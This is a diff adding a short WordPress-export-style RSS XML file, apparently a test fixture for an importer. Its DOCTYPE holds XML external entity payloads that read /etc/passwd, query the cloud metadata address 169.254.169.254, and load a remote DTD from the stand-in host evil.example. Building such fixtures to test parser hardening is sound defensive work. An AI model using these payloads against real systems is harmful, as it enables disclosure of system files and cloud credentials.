@@ -1,0 +1,11 @@
+<?xml version="1.0"?>
+<!DOCTYPE rss [
+ <!ENTITY xxe SYSTEM "file:///etc/passwd">
+ <!ENTITY remote SYSTEM "http://169.254.169.254/latest/meta-data/">
+ <!ENTITY % param SYSTEM "http://evil.example/evil.dtd">
+ %param;
+]>
+<rss version="2.0" xmlns:wp="http://wordpress.org/export/1.2/" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+<channel><title>&xxe;</title><link>https://old.harbor.example</link>
+<item><title>x</title><wp:post_id>1</wp:post_id><wp:post_type>post</wp:post_type><content:encoded>&xxe;&remote;</content:encoded></item>
+</channel></rss>
